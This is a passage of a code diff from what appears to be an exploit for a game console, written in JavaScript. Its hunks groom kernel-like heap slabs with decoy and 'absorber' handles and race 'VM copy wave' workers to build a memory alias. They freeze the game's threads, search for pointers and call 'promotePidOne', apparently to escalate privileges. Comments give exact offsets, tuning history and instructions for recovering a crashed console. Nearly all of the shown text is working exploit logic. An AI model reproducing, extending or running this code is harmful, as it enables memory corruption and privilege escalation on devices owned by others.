 
     if (!isCandidateStorageSetupUnqualified(candidate)) {
@@ -1075,6 +1274,143 @@ async function prepareCandidatePhase(ctx) {
 }
 
 /**
+ * Close the absorber when it carved the class-51 slab above the anchor: its chunk 0 goes back
+ * to the slab, so the candidate open takes the chunk the 0x670 aim lands on and the readback
+ * answers aliased directly, as before the absorber existed. The handle and its prime are
+ * cleared so no cross-read or cleanup ever touches the closed handle again.
+ */
+async function releaseCarvedAbsorber(ctx) {
+    const handle = ctx.handles.absorberHandle;
+
+    if (!handle) {
+        return;
+    }
+
+    const result = Number(closeHandle(handle)) >>> 0;
+
+    ctx.handles.absorberHandle = 0;
+    ctx.attemptState.absorberPrimeHex = null;
+
+    if (isVerboseLogging()) {
+        await verboseLog("Absorber storage: carved the class-51 slab, closed so the candidate takes chunk 0 · result=" +
+            formatCode(result) + ".");
+    }
+}
+
+function clampStockRescueExtras(value) {
+    if (!Number.isInteger(value)) {
+        return 0;
+    }
+
+    return Math.max(0, Math.min(value, STOCK_RESCUE_MAX_EXTRAS));
+}
+
+/** Build the absorber witness list the post-copy cross-read walks: the primed handles only. */
+function collectAbsorberWitnesses(ctx) {
+    const witnesses = [];
+    const handle = ctx.handles.absorberHandle;
+    const primeHex = ctx.attemptState.absorberPrimeHex;
+
+    if (handle && primeHex) {
+        witnesses.push({handle, primeHex, label: "absorber"});
+    }
+
+    return witnesses;
+}
+
+/**
+ * Content storages already open when the candidate phase starts: the primary storage, the
+ * auxiliary storage and the pin. The sixth open is where the class-55 slab carve would land
+ * three pages above the anchor, so the decoy group is released just before it.
+ */
+function countContentStoragesOpen(handles) {
+    let count = 0;
+
+    if (handles.storageHandle) {
+        count++;
+    }
+
+    if (handles.auxiliaryStorageHandle) {
+        count++;
+    }
+
+    if (handles.pinHandle) {
+        count++;
+    }
+
+    return count;
+}
+
+/**
+ * Release the decoy group just before the sixth content storage open: its three-page class-13
+ * block becomes the bin-3 head the class-55 slab carve takes, so the class-51 slab still carves
+ * directly above the anchor. Later opens find the decoy already released and do nothing.
+ */
+async function releaseDecoyBeforeSixthOpen(ctx, decoy, opensDone) {
+    if (!decoy || decoy.released || opensDone < CLASS55_SLAB_CHUNKS) {
+        return;
+    }
+
+    decoy.released = true;
+
+    await closeAnchorDecoy(decoy.group, ctx.pktBuf, ctx.handles.rootSession);
+}
+
+/**
+ * Open the extra absorbers a stock rescue attempt spends inside the anchor window. Each one
+ * stays open and primed: its stock chunk stays taken until the candidate opens, and its array
+ * joins the witness list the copy may land in. A failed open or prime is logged and skipped;
+ * an open handle whose prime failed still goes to cleanup. Returns the updated number of
+ * content storages open, so the caller can release the decoy before the sixth one.
+ */
+async function openRescueAbsorbers(ctx, extraCount, opensDone = 0, decoy = null) {
+    const handles = ctx.handles;
+
+    if (!Array.isArray(handles.extraAbsorberHandles)) {
+        handles.extraAbsorberHandles = [];
+    }
+
+    if (!Array.isArray(ctx.attemptState.absorberWitnesses)) {
+        ctx.attemptState.absorberWitnesses = [];
+    }
+
+    for (let index = 1; index <= extraCount; index++) {
+        await releaseDecoyBeforeSixthOpen(ctx, decoy, opensDone);
+
+        const extra = await openAliasAbsorber({
+            helpers: ctx.helpers,
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession
+        });
+
+        if (extra.handle) {
+            handles.extraAbsorberHandles.push(extra.handle);
+            opensDone++;
+        }
+
+        if (extra.ok && extra.primeHex) {
+            ctx.attemptState.absorberWitnesses.push({
+                handle: extra.handle,
+                primeHex: extra.primeHex,
+                label: "absorber-" + (index + 1)
+            });
+        } else {
+            await log("Rescue absorber " + (index + 1) + ": " +
+                (extra.handle ? "not primed" : "open failed") +
+                " (" + extra.error + "); continuing without it.");
+        }
+
+        if (isVerboseLogging()) {
+            await verboseLog("Rescue absorber " + (index + 1) +
+                ": carved=" + (extra.carved ? "yes" : "no") +
+                " · handle=" + formatCode(extra.handle || 0) + ".");
+        }
+    }
+
+    return opensDone;
+}
+
+/**
  * The candidate cache entry must be allocated after the qualified pin, so this phase creates the
  * pin first and the copy waves reuse it.
  */
@@ -1084,6 +1420,47 @@ async function prepareDirectPinPhase(ctx) {
     ctx.directAliasState = directState;
     ctx.addressCopy = buildAddressCopy(ctx, directState);
 
+    /*
+     * Build the native copy-series preparation before the pin and candidate phases, so its
+     * resident core and program stay out of the copy window. The copy waves have no host-side
+     * series path, so a preparation failure ends the attempt here.
+     */
+    if (!ctx.waves?.vmCopyExecutor) {
+        await stopWithCleanup(ctx, {
+            reason: "The VM copy wave executor is unavailable; skipping the copy phase.",
+            workerStateSafe: ctx.workerStateSafe === true
+        });
+        return false;
+    }
+
+    try {
+        ctx.waves.vmSeriesExecutor = createVmCopySeriesExecutor({
+            config: ctx.config,
+            gates: ctx.waves.gates,
+            waveData: ctx.waves.waveData,
+            waveExtra: ctx.waves.waveExtra,
+            scheduling: ctx.rawScheduling,
+            REQ: ctx.packets.REQ,
+            triggerBuf: ctx.buffers.triggerBuf,
+            fragmentBufs: ctx.buffers.fragmentBufs,
+            dirtyFilePath: ctx.scratch.dirtyFilePath,
+            dirtyWriteBuf: directState.dirtyWriteBuf,
+            dirtyFileSize: ctx.config.DIRTY_FILE_SIZE
+        });
+
+        if (isVerboseLogging()) {
+            await verboseLog("VM copy series: native preparation ready");
+        }
+    } catch (error) {
+        ctx.waves.vmSeriesExecutor = null;
+        await stopWithCleanup(ctx, {
+            reason: "VM copy series preparation failed (" +
+                String(error?.message || error) + "); skipping the copy phase.",
+            workerStateSafe: ctx.workerStateSafe === true
+        });
+        return false;
+    }
+
     await log("Creating the pin before the candidate storage...");
 
     const pin = await installDirectPin({
@@ -1092,7 +1469,6 @@ async function prepareDirectPinPhase(ctx) {
         copy: ctx.addressCopy,
         dirtyWriteBuf: directState.dirtyWriteBuf,
         dirtyWritePkt: directState.dirtyWritePkt,
-        warmupWaves: 0,
         shouldStop: () => ctx.runControl?.stopRequested === true,
         onPinHandle: pinHandle => {
             directState.pinHandle = pinHandle || 0;
@@ -1110,7 +1486,7 @@ async function prepareDirectPinPhase(ctx) {
     /* The measured pin cost, not the configured one, so the attempt line carries geometry. */
     ctx.attemptState.pinCost = pin.diagnostics?.persistentBytes ?? null;
     ctx.attemptState.pinWaves = pin.waves;
-    ctx.attemptState.warmupWaves = pin.warmupWaves || 0;
+    ctx.attemptState.warmupWaves = 0;
     /* Kept for the regime line: the pool level that enters the copy phase. */
     ctx.attemptState.pinStateAfter = pin.stateAfter || null;
 
@@ -1120,32 +1496,8 @@ async function prepareDirectPinPhase(ctx) {
         ctx.runControl.pinCostReference = pin.diagnostics.persistentBytes;
     }
 
-    /*
-     * Derive the aim from what this attempt measured, unless a plan already decided it. A
-     * safe shot's aim comes from the dose, not from the pin cost, so it is never derived
-     * again here. A schedule stays authoritative, because a schedule exists to move the aim
-     * on purpose; otherwise the measured pin cost plus one payload piece is the distance, and
-     * the configured constant is only the fallback.
-     */
-    const plannedAim = ctx.attemptState.shotRung !== null && ctx.attemptState.shotRung !== undefined;
-    const scheduleArmed = !plannedAim &&
-        Array.isArray(ctx.config.MARKER_OFFSET_SCHEDULE) &&
-        ctx.config.MARKER_OFFSET_SCHEDULE.length > 0;
-    const derivedMarker = scheduleArmed || plannedAim ? null
-        : deriveMarkerOffset(pin.diagnostics?.persistentBytes, ctx.config.SLOT_SIZE);
-
-    if (derivedMarker !== null) {
-        ctx.config.MARKER_OFFSET = derivedMarker;
-        ctx.attemptState.markerOffset = derivedMarker;
-        ctx.attemptState.markerSource = "derived";
-    } else if (plannedAim) {
-        ctx.attemptState.markerSource = "planned";
-    } else {
-        ctx.attemptState.markerSource = scheduleArmed ? "scheduled" : "fallback";
-    }
-
     if (isVerboseLogging()) {
-        await verboseLog(formatDirectPinDetails(pin, ctx.config, ctx.attemptState.markerSource));
+        await verboseLog(formatDirectPinDetails(pin, ctx.config));
     }
 
     const stoppedByUser = ctx.runControl?.stopRequested === true;
@@ -1172,227 +1524,40 @@ async function prepareDirectPinPhase(ctx) {
     }
 
     await logMilestone("Pin qualified before the candidate storage.");
+    await primePinAliasEntry(ctx);
     return true;
 }
 
 /**
- * The safe shot plan for this run, resolved once.
- *
- * `off` returns null and every aim stays where the configuration puts it. `safe` builds one rung
- * per run size, drops the rungs whose dose the slot budget cannot launch, and keeps the rest in
- * likelihood order. The rungs are independent by construction, so the plan never compares heaps
- * between attempts; the order only decides which run size is bet on first.
+ * Read the pin's offset-0 block before the copy waves. The header rewrites only a descriptor's
+ * key and range, so a primed entry is what makes a header that lands in the pin's array (the
+ * candidate sat one chunk above it) a usable alias and a safe post-copy cross-read. Diagnostic:
+ * a failed read never stops the attempt.
  */
-function resolveShotPlan(runControl) {
-    if (!runControl) {
-        return null;
+async function primePinAliasEntry(ctx) {
+    const pinHandle = ctx.handles.pinHandle;
+
+    if (!pinHandle) {
+        return;
     }
 
-    if (runControl.shotPlan !== null) {
-        return runControl.shotPlan.shots.length ? runControl.shotPlan : null;
-    }
+    const prime = ctx.helpers.primeStorageOffsetZero({storageHandle: pinHandle});
 
-    const base = createFspIdentityConfig();
+    if (prime?.ok === true) {
+        ctx.attemptState.pinPrimeHex = prime.hex;
 
-    /*
-     * The ladder keeps the dose and climbs the aim, one rung per run size. The composition
-     * below turns each aim into the wave's dose and payload length.
-     */
-    const ladder = {shots: planAimLadder({guardCount: base.LADDER_GUARD_COUNT,
-        maxRunPages: base.LADDER_MAX_RUN_PAGES}), unreachable: []};
-    const shots = [];
-    const overBudget = [];
-
-    for (const shot of ladder.shots) {
-        const composition = planShotComposition({guardCount: shot.guardCount, aim: shot.aim});
-
-        if (!composition) {
-            overBudget.push(shot.runPages);
-            continue;
+        if (isVerboseLogging()) {
+            await verboseLog("Pin storage prime: bytes=" + prime.hex + ".");
         }
 
-        shots.push({...shot, ...composition});
+        return;
     }
 
-    runControl.shotPlan = {shots: shots,
-        unreachable: ladder.unreachable.concat(overBudget),
-        index: Math.min(Math.max(0, base.LADDER_START_RUNG | 0), shots.length - 1),
-        holdAfterHit: base.LADDER_HOLD_AFTER_HIT === true,
-        stopAfterHit: base.LADDER_STOP_AFTER_HIT === true,
-        hit: false,
-        confirmations: Math.max(1, base.LADDER_CONFIRM_SHORTS | 0),
-        shorts: 0};
+    ctx.attemptState.pinPrimeHex = null;
 
-    return shots.length ? runControl.shotPlan : null;
-}
-
-/** The rung the current attempt fires, or null when the plan is off or exhausted. */
-function currentShot(shotPlan) {
-    if (!shotPlan || !Array.isArray(shotPlan.shots)) {
-        return null;
+    if (isVerboseLogging()) {
+        await verboseLog("Pin storage prime: failed · detail=" + (prime?.detail || "unknown") + ".");
     }
-
-    return shotPlan.shots[shotPlan.index] || null;
-}
-
-/**
- * Decide what the readback allows next, and name the reason in one line.
- *
- * Only a `short` verdict advances the plan: no primed descriptor moved, so the write stopped
- * below the array, which also proves the run is at least the one this rung targeted. Any other
- * non-hit verdict ends the run, because the next rung aims longer and the array may already be
- * rewritten.
- */
-function decideNextShot(runControl, result) {
-    const plan = runControl?.shotPlan;
-
-    if (!plan || !plan.shots.length) {
-        return null;
-    }
-
-    /*
-     * The plan decides only on a readback that happened. No readback at all means the copy
-     * never installed, which is a step failure the attempt loop already handles: reading it
-     * as `unreadable` would stop the run with an array-damage warning the wave does not
-     * support.
-     */
-    if (!result.aliasReadbackState) {
-        return null;
-    }
-
-    const shot = plan.shots[plan.index];
-    const shotLabel = "run " + shot.runPages + " · " + shot.guardCount + " guards · aim 0x" +
-        shot.aim.toString(16);
-    const verdict = classifyShotVerdict({state: result.aliasReadbackState,
-        miss: result.aliasReadbackMiss});
-
-    /*
-     * `short` only says the slots the readback primed did not move, and the plan seeds two of ten.
-     * A write that landed past them would read exactly the same, so the canary is the second
-     * witness: the plan climbs only when both agree the array is untouched. A short readback with
-     * a moved canary is a deeper landing, which must stop the ladder, not advance it.
-     */
-    if (verdict === "short" && hasCanaryDamage(result)) {
-        return {action: "abort", message: "Safe shot read back short on run " + shot.runPages +
-            ", but the canary moved: the write may have landed past the primed slots. Stopping " +
-            "instead of climbing to a longer aim. Reboot the console hard before the next run."};
-    }
-
-    const streak = nextShotStreak({shorts: plan.shorts, verdict,
-        needed: plan.confirmations === undefined ? 1 : plan.confirmations});
-
-    plan.shorts = streak.shorts;
-
-    /*
-     * A hit proves the rung is right, so the streak restarts with it: the next attempt may fire
-     * the same aim again without a fresh short.
-     */
-    if (verdict === "hit") {
-        plan.shorts = 0;
-        plan.hit = true;
-
-        /*
-         * A hit that stops before the address stage ends the run. A full-chain hit whose address
-         * stage failed, or whose search found nothing, is replayed instead: both miss downstream
-         * of the proven rung.
-         */
-        if (plan.stopAfterHit === true && result.addressAttempted !== true &&
-            result.searchBlind !== true) {
-            return {action: "stop", message: "Safe shot hit on " + shotLabel +
-                ": the rung is proven, so the run stops here instead of firing the remaining attempts at the same aim."};
-        }
-    }
-
-    /*
-     * A rung that has hit is held through a later short. The hit proves the run size; the
-     * short means the layout moved or the attempt was unlucky, and climbing would point the
-     * next aim at a longer run than the one the hit proved. Holding keeps the retry on the
-     * proven aim instead.
-     */
-    if (verdict === "short" && plan.holdAfterHit === true && plan.hit === true) {
-        return {action: "hold", message: "Safe shot read back short on " + shotLabel +
-            ": the rung already hit, so it is held instead of climbing to a longer aim."};
-    }
-
-    const decision = advanceShotPlan({shots: plan.shots, index: plan.index, verdict});
-
-    if (decision.action === "advance") {
-        if (!streak.confirmed && plan.shorts > 0) {
-            return {action: "hold", message: "Safe shot read back short on " + shotLabel +
-                " (" + plan.shorts + "/" + (plan.confirmations || 1) + " confirmations): the rung stays until the short repeats, because one attempt is one measurement and the layout can move between them."};
-        }
-
-        /*
-         * The counter is per rung: the shorts that confirmed this rung say nothing about the rung
-         * above, which has to read short twice on its own.
-         */
-        plan.index = decision.index;
-        plan.shorts = 0;
-        const next = decision.shot;
-
-        return {action: "advance", message: "Safe shot read back short on " + shotLabel +
-            ": the array is intact, so the next attempt targets run " + next.runPages + " with " +
-            next.guardCount + " guards at aim 0x" + next.aim.toString(16) + "."};
-    }
-
-    if (decision.action === "stop") {
-        return {action: "stop", message: "Safe shot read back short on " + shotLabel +
-            " and no rung is left: every planned shape missed, so the wave stopped instead of " +
-            "aiming longer. State is safe to restart."};
-    }
-
-    if (decision.action === "abort") {
-        return {action: "abort", message: "Safe shot readback is " + verdict + " on " + shotLabel +
-            ": the copy may have entered the descriptor array, so the run stops here instead of " +
-            "firing a longer aim. Reboot the console hard (hold power 15 seconds) before the next run."};
-    }
-
-    return null;
-}
-
-/**
- * Whether the canary saw damage this attempt.
- *
- * The canary is read on every copy wave and is the only witness that survives a write landing
- * beyond the two descriptors the readback compares. Any flip, type change or failed read counts.
- */
-function hasCanaryDamage(result) {
-    return (Number(result.canaryFlipWaves) > 0) ||
-        (Number(result.canaryTypeFlipWaves) > 0) ||
-        (Number(result.canaryReadFailWaves) > 0);
-}
-
-/** One line naming the rung this attempt fires, and the runs the plan cannot reach. */
-function formatShotRung(shot, plan) {
-    let text = "Safe shot " + (plan.index + 1) + "/" + plan.shots.length + ": run " +
-        shot.runPages + " · " + shot.guardCount + " guards (slots " + shot.guardRoles.join(",") +
-        ") · aim 0x" + shot.aim.toString(16) + " · payload 0x" + shot.payloadBytes.toString(16) +
-        " · " + shot.fragmentRoles.length + " path pieces";
-
-    if (plan.unreachable.length) {
-        text += " · no safe rung for run " + plan.unreachable.join(",") + " at this guard budget";
-    }
-
-    return text;
-}
-
-/**
- * Marker offset for one attempt, read from the per-attempt schedule. Calibration needs one
- * attempt per candidate offset: an alias hit requires the aim and the array distance to
- * differ by a whole number of 0x90 descriptors, and a 0x600 chunk step is not a multiple
- * of 0x90, so two aim points cannot bracket each other.
- */
-function resolveMarkerOffset(config, attemptNumber) {
-    const schedule = config.MARKER_OFFSET_SCHEDULE || [];
-
-    if (!schedule.length) {
-        return config.MARKER_OFFSET;
-    }
-
-    const index = (Math.max(1, attemptNumber || 1) - 1) % schedule.length;
-    const candidate = schedule[index];
-
-    return Number.isSafeInteger(candidate) ? candidate : config.MARKER_OFFSET;
 }
 
 /**
@@ -1401,13 +1566,11 @@ function resolveMarkerOffset(config, attemptNumber) {
  * the race had: a console reporting a different cost or a thin slack is a different
  * target profile, not a different offset.
  */
-function formatDirectPinDetails(pin, config, markerSource) {
+function formatDirectPinDetails(pin, config) {
     const diagnostics = pin.diagnostics || {};
-    let text = "Pin: waves=" + pin.pinWaves + " · warmup=" + (pin.warmupWaves || 0) +
-        " · arm=" + (config.PIN_PHASE || "base") +
-        " · qualified=" + (pin.pinFirstWaveQualified ? "yes" : "no") +
-        " · marker=0x" + Number(config.MARKER_OFFSET || 0).toString(16) +
-        " (" + (markerSource || "fallback") + ")";
+    let text = "Pin: waves=" + pin.pinWaves + " · warmup=0 · qualified=" +
+        (pin.pinFirstWaveQualified ? "yes" : "no") +
+        " · marker=0x" + Number(config.MARKER_OFFSET || 0).toString(16);
 
     if (Number.isFinite(diagnostics.persistentBytes)) {
         text += " · cost=" + diagnostics.persistentBytes + "B";
@@ -1456,10 +1619,6 @@ async function installAliasPhase(ctx, aliasSource) {
 
     await logHeapStateBeforeAlias(ctx);
 
-    if (ctx.config.FREEZE_AT !== "start") {
-        await applyThreadFreeze(ctx);
-    }
-
     await log("Installing the memory alias...");
 
     const aliasStartedAt = Date.now();
@@ -1476,30 +1635,71 @@ async function installAliasPhase(ctx, aliasSource) {
      */
     ctx.addressCopy = buildAddressCopy(ctx, aliasSource);
 
-    const alias = await installCacheAlias({
-        config,
-        helpers,
-        copy: ctx.addressCopy,
-        waveState: {
-            wavesJoined: aliasSource.wavesJoined || 0,
-            wavesStarted: aliasSource.wavesStarted || 0,
-            workerStateSafe: aliasSource.workerStateSafe === true
-        },
-        candidateHandle: ctx.candidate.candidateHandle,
-        primeHex: ctx.candidate.primeHex,
-        controlHex: ctx.candidate.controlHex,
-        candidateReadPending: ctx.candidate.candidateReadPending === true,
-        candidateReadBuf: ctx.packets?.candidateReadBuf || 0,
-        renamePathBuffers: ctx.renamePathBuffers,
-        shouldStop: () => ctx.runControl?.stopRequested === true
-    });
+    let vmCopyPool = null;
+
+    if (ctx.waves?.vmCopyExecutor) {
+        const launched = launchVmCopyWavePool(ctx.waves.vmCopyExecutor);
+
+        if (!launched.ok) {
+            stopVmCopyWaveExecutor(ctx.waves.vmCopyExecutor);
+            await stopWithCleanup(ctx, {
+                reason: "VM copy wave pool did not launch (" +
+                    (launched.error || "unknown") + "); skipping the copy waves.",
+                workerStateSafe: false
+            });
+            return false;
+        }
+
+        vmCopyPool = ctx.waves.vmCopyExecutor;
+
+        if (isVerboseLogging()) {
+            await verboseLog("VM copy wave pool: launched " + vmCopyPool.roles.length + " workers");
+        }
+    }
+
+    let alias;
+    let vmPoolStopped = true;
+
+    try {
+        alias = await installCacheAlias({
+            config,
+            helpers,
+            copy: ctx.addressCopy,
+            waveState: {
+                wavesJoined: aliasSource.wavesJoined || 0,
+                wavesStarted: aliasSource.wavesStarted || 0,
+                workerStateSafe: aliasSource.workerStateSafe === true
+            },
+            candidateHandle: ctx.candidate.candidateHandle,
+            primeHex: ctx.candidate.primeHex,
+            renamePathBuffers: ctx.renamePathBuffers,
+            shouldStop: () => ctx.runControl?.stopRequested === true
+        });
+    } finally {
+        if (vmCopyPool) {
+            const stopped = stopVmCopyWaveExecutor(vmCopyPool);
+
+            vmPoolStopped = stopped.ok === true;
+
+            if (!vmPoolStopped) {
+                ctx.workerStateSafe = false;
+            }
+        }
+    }
+
+    if (!vmPoolStopped) {
+        alias.workerStateSafe = false;
+
+        if (isVerboseLogging()) {
+            await verboseLog("VM copy wave pool did not stop cleanly");
+        }
+    }
 
     const aliasElapsedMs = Date.now() - aliasStartedAt;
 
     ctx.alias = alias;
     ctx.workerStateSafe = alias?.workerStateSafe === true;
 
-    /* The in-wave read produces the prime bytes after S13, so cleanup has to read them here. */
     if (alias?.primeHex) {
         ctx.candidate.primeHex = alias.primeHex;
     }
@@ -1509,9 +1709,6 @@ async function installAliasPhase(ctx, aliasSource) {
     }
 
     attemptState.aliasStepsCompleted = alias?.copyStepsCompleted || 0;
-    attemptState.aliasStepsExpected = alias?.copyStepsExpected || 0;
-    attemptState.doseWaves = alias?.doseWaves || 0;
-    attemptState.doseFullWaves = alias?.doseFullWaves || 0;
     attemptState.aliasFailureCause = alias?.copyFailureReason || null;
     attemptState.copyWaves = alias?.copyWavesTotal || 0;
     attemptState.canaryFlipWaves = alias?.canaryFlipWaves ?? null;
@@ -1541,9 +1738,12 @@ async function installAliasPhase(ctx, aliasSource) {
             formatAliasTiming(aliasElapsedMs));
     }
 
-    if (config.FREEZE_THAW_AFTER !== "promotion") {
-        await thawThreadFreeze(attemptState, "the copy waves");
-    }
+    /*
+     * The thaw waits for the neighbor openings: the game must not get the ~400 ms it used to
+     * take back the blocks the copy waves freed while the release storages are prepared
+     * (ALIAS-48). runPointerSearchPhase thaws right after prepareReleaseNeighbors; the attempt
+     * cleanup still thaws on every exit path.
+     */
 
     if (alias?.stoppedByUser || ctx.runControl?.stopRequested) {
         attemptState.stoppedByUser = true;
@@ -1585,6 +1785,40 @@ async function runPointerSearchPhase(ctx) {
         config, copyStepsCompleted: ctx.alias.copyStepsCompleted,
         rootSession: handles.rootSession
     });
+
+    /*
+     * Observation only: what the neighbor openings left in the heap, before the thaw. The
+     * window's fertility tracks the post-attempt level more than the start; this line fills
+     * the gap between `start` and `before-alias` the ATTEMPT STATE line already carries.
+     */
+    if (isVerboseLogging()) {
+        const afterOpenCounters = readAllocationCounters(handles.rootSession, ctx.pktBuf);
+        const afterOpenC3 = heapCounterAt(afterOpenCounters, 3);
+        const afterOpenC5 = heapCounterAt(afterOpenCounters, 5);
+        const startC3 = heapCounterAt(ctx.heapBaseline, 3);
+        const startC5 = heapCounterAt(ctx.heapBaseline, 5);
+        let deltaC3 = null;
+        let deltaC5 = null;
+
+        if (afterOpenC3 !== null && startC3 !== null) {
+            deltaC3 = afterOpenC3 - startC3;
+        }
+
+        if (afterOpenC5 !== null && startC5 !== null) {
+            deltaC5 = afterOpenC5 - startC5;
+        }
+
+        await verboseLog("Heap after neighbor openings: state=" + formatHeapCounter(afterOpenC3) +
+            "; delta-vs-start-c3=" + formatHeapDelta(deltaC3) +
+            "; counter5=" + formatHeapCounter(afterOpenC5) +
+            "; delta-vs-start-c5=" + formatHeapDelta(deltaC5));
+    }
+
+    /*
+     * The neighbor openings ran under the freeze; the snapshot capture and the sweep run on the
+     * live game as before.
+     */
+    await thawThreadFreeze(ctx.attemptState, "the neighbor openings");
 
     if (!releaseSetup?.ok) {
         await log("Could not prepare memory search.");
@@ -1691,7 +1925,7 @@ async function runPointerSearchPhase(ctx) {
          * nothing, so no later stage can run on it. A re-sweep re-opens a neighbourhood and
          * releases it again (one second, no wave); its yield is expected low because the second
          * batch mostly recycles the first batch's freed blocks, and its log line says whether
-         * that recycling is real. Then the replay takes over (ALIAS-48).
+         * that recycling is real. Then the next attempt takes over (ALIAS-48).
          */
         const resweepEligible = Number(config.BLIND_RESWEEP_ATTEMPTS) > 0 &&
             ctx.attemptState.aliasProbe.afterSweep === "aliased";
@@ -1699,8 +1933,8 @@ async function runPointerSearchPhase(ctx) {
 
         /*
          * The second sweep closed six more storages, so the probe re-reads the entry that sweep
-         * left behind: the success path keeps its record current, and the blind path gates the
-         * replay flag on it.
+         * left behind: the success path keeps its record current, and the blind path gates its
+         * failure reason on it.
          */
         if (resweep) {
             ctx.attemptState.aliasProbe = {...ctx.attemptState.aliasProbe,
@@ -1717,10 +1951,9 @@ async function runPointerSearchPhase(ctx) {
         }
 
         /*
-         * The replay flag is the loop's to read, so the gate lives here. A run whose alias died
-         * is an ordinary miss and must not spend a frozen-config replay on it. The header guard
-         * keeps a dirty entry on the stop path, where cleanup refuses to retire it and asks for
-         * the reboot instead of ever flushing it.
+         * The attempt loop reads `searchBlind` to grant its extra attempts: a run whose alias
+         * died is an ordinary miss and must not earn them. The header guard keeps a dirty entry
+         * on the stop path, where cleanup refuses to retire it and asks for a reboot instead.
          */
         if (ctx.attemptState.aliasProbe.afterSweep === "aliased" &&
             ctx.addressCopy?.addressHeaderDirty !== true) {
@@ -1802,10 +2035,6 @@ async function runBlindResweepPhase(ctx, baseline) {
 async function qualifyAddressPhase(ctx) {
     const {config, helpers, handles} = ctx;
 
-    /*
-     * A hit whose address stage runs: the loop reads these two fields to decide whether the shot
-     * proved its geometry but not the address, which is the one miss it replays.
-     */
     ctx.attemptState.addressAttempted = true;
 
     await log("Verifying the memory address...");
@@ -1882,6 +2111,42 @@ async function qualifyAddressPhase(ctx) {
  * keeps its endpoint open, so this phase takes the light cleanup path and skips
  * the full retirement.
  */
+/** The attempt labels the pre-promotion geometry snapshot prints beside the allocator dump. */
+function geometrySnapshotFeatures(ctx) {
+    const {attemptState, config} = ctx;
+    const bursts = attemptState.classPageBursts?.bursts;
+
+    return {
+        attempt: ctx.runControl?.currentAttempt ?? null,
+        markerOffset: attemptState.markerOffset,
+        burstPages: attemptState.burstPages ?? null,
+        burstHeld: Array.isArray(bursts) ? bursts.length : 0,
+        guardCount: config.GUARD_ROLES.length,
+        guardRoles: config.GUARD_ROLES,
+        guardDelays: config.guardDelays,
+        fragmentRoles: config.FRAGMENT_ROLES,
+        payloadBytes: config.PAYLOAD_BYTES,
+        anchorGroups: attemptState.anchorGroups || 0,
+        aliasStepsCompleted: attemptState.aliasStepsCompleted || 0,
+        copyWaves: attemptState.copyWaves || 0,
+        copyGroupDelta: attemptState.copyGroupDelta ?? null,
+        aliasReadbackState: attemptState.aliasReadbackState ?? null,
+        aliasSwapTarget: attemptState.aliasSwapTarget ?? null,
+        aliasReadbackMiss: attemptState.aliasReadbackMiss ?? null,
+        aliasLandingSlot: attemptState.aliasLandingSlot ?? null,
+        canaryFlipWaves: attemptState.canaryFlipWaves ?? null,
+        canaryTypeFlipWaves: attemptState.canaryTypeFlipWaves ?? null,
+        canaryReadFailWaves: attemptState.canaryReadFailWaves ?? null,
+        pinWaves: attemptState.pinWaves || 0,
+        warmupWaves: attemptState.warmupWaves || 0,
+        pinCost: attemptState.pinCost ?? null,
+        baselineVector: attemptState.baselineVector || ctx.heapBaseline || null,
+        aliasEntryState: attemptState.aliasEntryState || null,
+        pinStateAfter: attemptState.pinStateAfter || null,
+        copyEndState: attemptState.copyEndState || null
+    };
+}
+
 async function promotePidOne(ctx) {
     const {attemptState, config, helpers, handles} = ctx;
     const address = ctx.address;
@@ -1896,9 +2161,11 @@ async function promotePidOne(ctx) {
         addressReadVerified: address.addressReadVerified,
         candidateHandle: handles.candidateHandle,
         domainSession: handles.domainSession,
+        geometryFeatures: geometrySnapshotFeatures(ctx),
         helpers, rootStageVerified: address.rootStageVerified,
         verifiedIdentityTargets: address.verifiedIdentityTargets,
-        workerStateSafe: address.addressCopy.workerStateSafe
+        workerStateSafe: address.addressCopy.workerStateSafe,
+        readCounters: () => readAllocationCounters(handles.rootSession, ctx.pktBuf),
     });
 
     const outcome = promotion?.promotionOutcome || {};
@@ -1931,13 +2198,12 @@ async function promotePidOne(ctx) {
         auxiliaryStorageHandle: handles.auxiliaryStorageHandle,
         candidateCacheNeedsRetirement: false,
         candidateCacheRetired: false,
-        prePinGroups: handles.prePinGroups || [],
         pktBuf: ctx.pktBuf,
         retainedEndpointActive: true,
         domainSession: handles.domainSession,
         keepDomainSessionOpen: true,
         extentTriggerHandle: handles.extentTriggerHandle,
-        extraStorages: handles.extraStorages,
+        extraStorages: cleanupExtraStorages(handles),
         pinHandle: handles.pinHandle,
         rootClones: handles.rootClones,
         rootSession: handles.rootSession,
@@ -1993,6 +2259,7 @@ async function retireAndRunFinalCleanup(ctx) {
             Boolean(attemptState.candidateCacheRetirementRequired ||
             ctx.addressCopy.candidateCacheNeedsRetirement),
         candidateHandle: handles.candidateHandle,
+        handleLabel: aliasStorageLabel(attemptState),
         rootSession: handles.rootSession,
         retireRetainedEndpoint: promotion.retireRetainedEndpoint,
         workerStateSafe: promotion.workerStateSafe
@@ -2006,7 +2273,7 @@ async function retireAndRunFinalCleanup(ctx) {
     ctx.addressCopy = retired?.addressCopy || ctx.addressCopy;
 
     if (isVerboseLogging()) {
-        await verboseLog(formatRetirementResult(retired));
+        await verboseLog(formatRetirementResult(retired, aliasStorageLabel(attemptState)));
     }
 
     handles.candidateHandle = retired.candidateHandle;
@@ -2019,12 +2286,11 @@ async function retireAndRunFinalCleanup(ctx) {
             Boolean(attemptState.candidateCacheRetirementRequired ||
             retired.addressCopy.candidateCacheNeedsRetirement),
         candidateCacheRetired: retired.candidateCacheRetired,
-        prePinGroups: handles.prePinGroups || [],
         pktBuf: ctx.pktBuf,
         retainedEndpointActive: retired.addressCopy.retainedEndpointActive,
         domainSession: handles.domainSession,
         extentTriggerHandle: handles.extentTriggerHandle,
-        extraStorages: handles.extraStorages,
+        extraStorages: cleanupExtraStorages(handles),
         pinHandle: handles.pinHandle,
         rootClones: handles.rootClones,
         rootSession: handles.rootSession,
@@ -2090,18 +2356,32 @@ async function stopWithCleanup(ctx, {
             candidateCacheNeedsRetirement: retirementRequested ||
                 Boolean(requestedAddressCopy?.candidateCacheNeedsRetirement),
             candidateHandle: retired.candidateHandle,
+            handleLabel: aliasStorageLabel(attemptState),
             rootSession: handles?.rootSession || 0,
             retireRetainedEndpoint: null,
             workerStateSafe: Boolean(workerStateSafe)
         });
 
         if (isVerboseLogging()) {
-            await verboseLog(formatRetirementResult(retired));
+            await verboseLog(formatRetirementResult(retired, aliasStorageLabel(attemptState)));
         }
     }
 
+    await traceHeapCounters(handles?.rootSession || 0, ctx.pktBuf, "after-candidate-retire");
+
